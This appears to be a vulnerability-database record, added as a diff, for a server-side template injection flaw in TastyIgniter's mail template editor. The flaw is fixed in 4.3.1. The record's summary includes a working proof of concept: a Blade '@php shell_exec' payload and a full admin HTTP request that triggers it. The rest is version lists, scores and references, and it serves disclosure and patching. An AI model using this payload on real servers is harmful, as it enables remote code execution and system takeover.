@@ -1,0 +1,191 @@
+advisory_id: GHSA-743w-g9pf-8p94
+datasource_id: github_osv/GHSA-743w-g9pf-8p94
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-743w-g9pf-8p94/GHSA-743w-g9pf-8p94.json
+aliases:
+  - CVE-2026-69178
+summary: "TastyIgniter mail template editor allows remote code execution via server-side template\
+  \ injection\n### Summary\n**Where:** `POST /admin/mail_templates/edit/{id}` → body field \
+  \ \n**Who can trigger:** Any admin user with `Admin.MailTemplates` permission  \n**Impact:**\
+  \ Arbitrary PHP execution on the server — full RCE\n\n### Details\nThe Mail templates is vulnerable\
+  \ to SSTI and did not perform an validation and sanitization.\n\n### PoC\n\n- login as admin\n\
+  - create new mail template with following command\n\n```\n@php echo shell_exec('echo \"RCE\
+  \ Executed\";id'); @endphp\n```  \n\n- save the request\n- execute the request using `X-IGNITER-REQUEST-HANDLER:\
+  \ onTestTemplate`\n\nRequest\n```http\nPOST /admin/mail_templates/edit/20 HTTP/1.1\nHost:\
+  \ localhost:8888\nContent-Length: 47\nUser-Agent: Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36\
+  \ (KHTML, like Gecko) Chrome/146.0.0.0 Safari/537.36\nsec-ch-ua-platform: \"Linux\"\nX-CSRF-TOKEN:\
+  \ L22Pxu6L5hHmHgoC4RB1Zz5Py16muXvsRIOBtxuY\nAccept-Language: en-US,en;q=0.9\nsec-ch-ua: \"\
+  Not-A.Brand\";v=\"24\", \"Chromium\";v=\"146\"\nsec-ch-ua-mobile: ?0\nX-Requested-With: XMLHttpRequest\n\
+  X-IGNITER-REQUEST-PARTIALS: \nAccept: */*\nContent-Type: application/x-www-form-urlencoded;\
+  \ charset=UTF-8\nX-IGNITER-REQUEST-HANDLER: onTestTemplate\nOrigin: http://localhost:8888\n\
+  Sec-Fetch-Site: same-origin\nSec-Fetch-Mode: cors\nSec-Fetch-Dest: empty\nReferer: http://localhost:8888/admin/mail_templates/edit/20\n\
+  Accept-Encoding: gzip, deflate, br\nCookie: laravel_session=eyJpdiI6IkxRY3hrdXkyY01mN3RONXZwNjlDRnc9PSIsInZhbHVlIjoibkZSNHNWWW5hTDZtWXpIbmdnUkM0aFJZZFJRM2V5czVXWUd6TkxwUVFhUUplVGNuY3B5Z1NKZk9TMlc1R1c3akhoakpaUE9MM0ZUcW5tclBtZi80ZXExR3hpUm5hOU40UDl0NWNSWUpNUmNmU043Qmx4aEk4ZWxQQnZUanBPUHoiLCJtYWMiOiI5YmRkMGQ0M2I5M2EzYzRmNGJjOGU5ODhkY2M2MmU1MmI0ODYzYjc5YjQ2OTIzY2Y2NDJiZTRhZDBmOTQyNDUwIiwidGFnIjoiIn0%3D;\
+  \ remember_igniter-admin_d89cc32487145546aea44c0efb53f29c32adfc35=eyJpdiI6IjhvRGwrR1drU2JrTEhqcHh6QlNRdFE9PSIsInZhbHVlIjoiT2dpbUpNMGZkZzZUNVNZTFkyOFJtc25sZ2FXR3NxQ3JLMFBWUk5wNnl2WWtaNlpsNnBDYldFNkpMbEFKeVhnbjZWQW1MZzZPT3NjNlV0V3l5Z1NMVG9jamNFK0dzbFA4LzZhREFSNFFHQVNSTmJYOEFiOG0rZ0s2T1VQVmdCTlNrMVZ2dHBqMXMxazV5QWp2cXRCSjhoaU81aTlDeVBzaC9nbHlJRlM5SlYveDdTL2RUSG56NGZLQWNqOHVUTW5XalhjdWpwN1c3TjF6OGw3WVpNUndrZUY3dmRDQy8zR1J6MzJtaE81L1VxMD0iLCJtYWMiOiJmYzI5Y2E0ZTkyOTUyN2I5YmYzZjQzZWE0MDY2YTk0NTRkOWQ3MTEyODRmZjBjNzU2MGMyZWQwNmEwYWY5MDc1IiwidGFnIjoiIn0%3D;\
+  \ XSRF-TOKEN=eyJpdiI6IlZpTmZQTTREUHhpTE44ZUgxZVZ5Zmc9PSIsInZhbHVlIjoiOTRWSUtCQjM2ZmRwdjA3MVI2aHBjM3dITDViL0t0ajlPd1dTQ0xCZ3IxVGNGQWk2bzlDUEtLeFRZTlBXZDc2V0tuREZWVTVBakJTRjU4d052aEZxeUEvcU1BVFhmMjlPY2RGOHdWY1p4d25saSs0UHovZzFQaU1FeU9vKy9tbEoiLCJtYWMiOiJlZmRhNjZmNWU0MmY2MjZjYzJjNjMyY2JlNTMwNmJjZDMxOTU3MzFkOWQ4MDZiOGVkM2I3ZmY4NTAxOTdhYTU5IiwidGFnIjoiIn0%3D;\
+  \ tastyigniter_session=eyJpdiI6IjRVU3c4T2Y2dnVhREtyZkxQZitPUHc9PSIsInZhbHVlIjoiWFFXaDVNbzJISlJZRjdRTVI3L2FNYUNxdklvVHZpb3FwNFA4M2J0aTBqNFI2VU8vL09lYWhlOVd3K1lhdFR5eEJTWUxxLzRHM0Z5KzlaUkhCOTdVMDEzc25PaWNzOE1yWW9PQkZSWHZZUVJGNnRkNGRuWVhvRC82RVl5YTU1ZnciLCJtYWMiOiI0ZjY2ODIxYWU1N2FkYmUxNGM5OWQ4ODU0MDU2YzRhODY1MmFlNmVkOTgwZTIzN2E0YjE0Y2MwMzg3NTc4MTZhIiwidGFnIjoiIn0%3D\n\
+  Connection: keep-alive\n\n_token=L22Pxu6L5hHmHgoC4RB1Zz5Py16muXvsRIOBtxuY\n```\n\n- For the\
+  \ response, can check in the log.\n\n<img width=\"1315\" height=\"516\" alt=\"image\" src=\"\
+  https://github.com/user-attachments/assets/2b6a01bf-14d2-4b33-b1d4-d0e284b54107\" />\n\n \
+  \  \n\n### Impact\nIf attacker have access to admin user, it is possible to abuse this vulnerability\
+  \ to gain access into the system."
+impacted_packages:
+  - purl: pkg:composer/tastyigniter/tastyigniter
+    affected_versions: vers:composer/<4.3.1
+    fixed_versions: vers:composer/4.3.1
+    affected_packages:
+      - pkg:composer/tastyigniter/tastyigniter@0.5.0
+      - pkg:composer/tastyigniter/tastyigniter@1.0.0
+      - pkg:composer/tastyigniter/tastyigniter@1.1.0
+      - pkg:composer/tastyigniter/tastyigniter@1.2.0
+      - pkg:composer/tastyigniter/tastyigniter@1.2.1
+      - pkg:composer/tastyigniter/tastyigniter@1.3.0
+      - pkg:composer/tastyigniter/tastyigniter@1.3.1
+      - pkg:composer/tastyigniter/tastyigniter@1.4.0
+      - pkg:composer/tastyigniter/tastyigniter@1.4.1
+      - pkg:composer/tastyigniter/tastyigniter@2.1.0-rc.1
+      - pkg:composer/tastyigniter/tastyigniter@2.1.0-rc.2
+      - pkg:composer/tastyigniter/tastyigniter@2.1.0
+      - pkg:composer/tastyigniter/tastyigniter@2.1.1
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.2
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.3
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.4
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.5
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.6
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.7
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.8
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.9
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.9.1
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.10
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.11
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.12
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.13
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.14
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.15
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.16
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.17
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.18
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.19
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.20
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.20.1
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.21
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.22
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.22.1
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.22.2
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.22.3
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.22.4
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.23
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.23.1
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.23.2
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.24
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.24.1
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.24.2
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.24.3
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.24.4
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.25
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.25.1
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.25.2
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.26
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.27
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4-beta.28
+      - pkg:composer/tastyigniter/tastyigniter@3.0.4
+      - pkg:composer/tastyigniter/tastyigniter@3.0.5
+      - pkg:composer/tastyigniter/tastyigniter@3.0.6
+      - pkg:composer/tastyigniter/tastyigniter@3.0.7
+      - pkg:composer/tastyigniter/tastyigniter@3.0.8
+      - pkg:composer/tastyigniter/tastyigniter@3.1.0-rc.1
+      - pkg:composer/tastyigniter/tastyigniter@3.1.0
+      - pkg:composer/tastyigniter/tastyigniter@3.1.1
+      - pkg:composer/tastyigniter/tastyigniter@3.1.2
+      - pkg:composer/tastyigniter/tastyigniter@3.2.0
+      - pkg:composer/tastyigniter/tastyigniter@3.2.1
+      - pkg:composer/tastyigniter/tastyigniter@3.2.2
+      - pkg:composer/tastyigniter/tastyigniter@3.3.0
+      - pkg:composer/tastyigniter/tastyigniter@3.3.1
+      - pkg:composer/tastyigniter/tastyigniter@3.3.2
+      - pkg:composer/tastyigniter/tastyigniter@3.4.0
+      - pkg:composer/tastyigniter/tastyigniter@3.4.1
+      - pkg:composer/tastyigniter/tastyigniter@3.5.0
+      - pkg:composer/tastyigniter/tastyigniter@3.5.1
+      - pkg:composer/tastyigniter/tastyigniter@3.5.2
+      - pkg:composer/tastyigniter/tastyigniter@3.5.3
+      - pkg:composer/tastyigniter/tastyigniter@3.5.4
+      - pkg:composer/tastyigniter/tastyigniter@3.5.5
+      - pkg:composer/tastyigniter/tastyigniter@3.6.0
+      - pkg:composer/tastyigniter/tastyigniter@3.6.1
+      - pkg:composer/tastyigniter/tastyigniter@3.6.3
+      - pkg:composer/tastyigniter/tastyigniter@3.6.4
+      - pkg:composer/tastyigniter/tastyigniter@3.6.5
+      - pkg:composer/tastyigniter/tastyigniter@3.6.6
+      - pkg:composer/tastyigniter/tastyigniter@3.6.7
+      - pkg:composer/tastyigniter/tastyigniter@3.6.8
+      - pkg:composer/tastyigniter/tastyigniter@3.6.9
+      - pkg:composer/tastyigniter/tastyigniter@3.7.0
+      - pkg:composer/tastyigniter/tastyigniter@3.7.1
+      - pkg:composer/tastyigniter/tastyigniter@3.7.2
+      - pkg:composer/tastyigniter/tastyigniter@3.7.3
+      - pkg:composer/tastyigniter/tastyigniter@3.7.4
+      - pkg:composer/tastyigniter/tastyigniter@3.7.5
+      - pkg:composer/tastyigniter/tastyigniter@3.7.6
+      - pkg:composer/tastyigniter/tastyigniter@3.7.7
+      - pkg:composer/tastyigniter/tastyigniter@4.0.0-beta.1
+      - pkg:composer/tastyigniter/tastyigniter@4.0.0
+      - pkg:composer/tastyigniter/tastyigniter@4.0.1
+      - pkg:composer/tastyigniter/tastyigniter@4.0.2
+      - pkg:composer/tastyigniter/tastyigniter@4.0.3
+      - pkg:composer/tastyigniter/tastyigniter@4.0.4
+      - pkg:composer/tastyigniter/tastyigniter@4.2.0
+      - pkg:composer/tastyigniter/tastyigniter@4.2.1
+      - pkg:composer/tastyigniter/tastyigniter@4.2.2
+      - pkg:composer/tastyigniter/tastyigniter@4.2.3
+      - pkg:composer/tastyigniter/tastyigniter@4.2.4
+      - pkg:composer/tastyigniter/tastyigniter@4.2.5
+      - pkg:composer/tastyigniter/tastyigniter@4.3.0
+    fixed_packages:
+      - pkg:composer/tastyigniter/tastyigniter@4.3.1
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/tastyigniter/core
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/tastyigniter/core
+        commit: 785aa660f77fee9a221857b8b1f11b68a35fd257
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '9.1'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:H/UI:N/S:C/C:H/I:H/A:H
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-743w-g9pf-8p94/GHSA-743w-g9pf-8p94.json
+  - score: CRITICAL
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-1336
+references:
+  - url: https://github.com/tastyigniter/core/commit/785aa660f77fee9a221857b8b1f11b68a35fd257
+    reference_type:
+    reference_id:
+  - url: https://github.com/tastyigniter/core/releases/tag/v4.3.1
+    reference_type:
+    reference_id:
+  - url: https://github.com/tastyigniter/TastyIgniter
+    reference_type:
+    reference_id:
+  - url: https://github.com/tastyigniter/TastyIgniter/security/advisories/GHSA-743w-g9pf-8p94
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-11-25 22:24:13+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '8.2'
+  risk_score: '4.1'
